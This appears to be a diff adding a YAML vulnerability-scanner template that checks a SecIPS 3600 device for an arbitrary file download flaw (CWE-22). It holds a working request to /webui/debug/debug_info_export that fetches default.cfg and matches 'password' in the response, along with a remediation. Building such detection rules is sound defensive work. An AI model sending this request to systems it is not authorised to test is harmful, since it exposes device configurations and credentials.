@@ -1,0 +1,83 @@
+Checked: false
+Id: 1
+VulnIde: vuln-Tss-2477
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /webui/debug/debug_info_export?filename=default.cfg
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: password
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: service-type
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: system
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网神 SecIPS 3600 debug_info_export 任意文件下载漏洞
+    Description: |-
+      网神 SecIPS 3600 debug_info_export接口存在任意文件下载漏洞，攻击者通过漏洞可以获取服务器敏感文件
+      路径穿越/文件读取读取特征文件（\.(cfg|conf|ini)(\?|$|%)），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: plain app="网神-SecIPS"
+  en:
+    Name: SecIPS Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (\.(cfg|conf|ini)(\?|$|%)); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: SecIPS
+PocType: yaml
+AddTime: 2026-10-22T14:29:49.7987427+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/23b27ab797107da5121a81c6f4d7ae8c
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: 78f6b635f0141a2be1d0b33dfeeb7a21
+Vip: 0
